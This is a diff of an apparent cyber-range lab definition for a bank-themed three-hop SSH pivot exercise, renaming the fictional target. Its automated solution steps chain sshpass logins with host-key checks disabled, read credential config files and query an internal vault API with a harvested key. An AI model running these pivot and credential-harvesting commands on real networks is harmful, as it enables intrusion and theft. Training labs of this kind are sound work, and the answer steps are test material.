@@ -1,4 +1,4 @@
-title: Meridian Trust Bank - Three-Hop Pivot
+title: Trailline - Three-Hop Pivot
 category: post-exploitation
 difficulty: intermediate
 estimated_time: 55
@@ -21,7 +21,7 @@ learning_concepts:
   - "lateral movement"
   - "credential access"
   - "impact assessment"
-  - "meridian trust bank - three-hop pivot"
+  - "trailline trust bank - three-hop pivot"
   - "ssh into the teller workstation using provided"
 competency_tags:
   - "post_exploitation.three_hop_pivot"
@@ -54,7 +54,7 @@ owner: "OpenCyberRange Curriculum"
 content_version: "2.5.3"
 reviewed_at: "2026-11-08"
 review_status: "automated static proof; live walkthrough pending"
-description: "Starting from a compromised teller workstation, pivot through three internal hosts at Meridian Trust Bank. Extract credentials from config files on each hop to reach the core API server and retrieve the assessment flag."
+description: "Starting from a compromised teller workstation, pivot through three internal hosts at Trailline. Extract credentials from config files on each hop to reach the core API server and retrieve the assessment flag."
 
 randomize_ip_offsets: true
 visibility: course
@@ -62,7 +62,7 @@ week: 11
 flag: "OCR{thr33_h0p_l4t3r4l}"
 
 scenario: |
-  Meridian Trust Bank, a mid-size commercial bank headquartered in Denver, has
+  Trailline, a mid-size commercial bank headquartered in Denver, has
   engaged your red team for an internal network penetration test. Phase 1 is
   complete - your team obtained SSH credentials for a teller workstation through
   a social engineering engagement:
@@ -71,7 +71,7 @@ scenario: |
     Password: M3r1d14n_T3ll3r#
 
   Your team lead, Sarah Chen, briefs you: "We have a foothold on one of their
-  teller machines. Meridian's CISO insists their internal segmentation prevents
+  teller machines. Trailline's CISO insists their internal segmentation prevents
   lateral movement - the teller systems can't reach anything sensitive. I need
   you to prove otherwise. Work your way from the teller box to their app server,
   then from there to the core banking API. Each hop should get you closer to
@@ -158,7 +158,7 @@ topology:
       access: "internal"
 
 troubleshooting: "If the target is unreachable, confirm the lab is running and use the hostname shown in the exercise. If a command returns an unexpected error, check the port, path, and credentials before assuming the technique failed. Report a persistent technical failure to the instructor so it is not mistaken for learning difficulty."
-defensive_takeaways: "Disable unused services, enforce key-based SSH with least privilege, and alert on unexpected authentication or command execution. In this lab, apply that to meridian trust bank - three-hop pivot and record the evidence before recommending the fix."
+defensive_takeaways: "Disable unused services, enforce key-based SSH with least privilege, and alert on unexpected authentication or command execution. In this lab, apply that to trailline trust bank - three-hop pivot and record the evidence before recommending the fix."
 test:
   steps:
     - name: "SSH to host-a as teller"
@@ -182,12 +182,12 @@ test:
       timeout: 25
 
     - name: "Read API config from host-b and get token 2"
-      command: "sshpass -p '{cred.teller.pass}' ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null {cred.teller.user}@{target.host-a} \"sshpass -p '{cred.appuser.pass}' ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null {cred.appuser.user}@{target.host-b} 'cat /opt/meridian/services/api-gateway/config.yml 2>/dev/null && echo --- && cat /home/appuser/marker.txt'\" 2>&1"
+      command: "sshpass -p '{cred.teller.pass}' ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null {cred.teller.user}@{target.host-a} \"sshpass -p '{cred.appuser.pass}' ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null {cred.appuser.user}@{target.host-b} 'cat /opt/trailline/services/api-gateway/config.yml 2>/dev/null && echo --- && cat /home/appuser/marker.txt'\" 2>&1"
       expect: "h0p"
       timeout: 25
 
     - name: "Curl host-c API with discovered API key to get token 3"
-      command: "sshpass -p '{cred.appuser.pass}' ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null {cred.appuser.user}@{target.host-b} 'curl -s -H \"X-API-Key: MTB_k3y_h0p_l4t3r4l\" http://meridian-core:8080/api/vault' 2>&1"
+      command: "sshpass -p '{cred.appuser.pass}' ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null {cred.appuser.user}@{target.host-b} 'curl -s -H \"X-API-Key: MTB_k3y_h0p_l4t3r4l\" http://trailline-core:8080/api/vault' 2>&1"
       expect: "l4t3r4l"
       timeout: 15
 
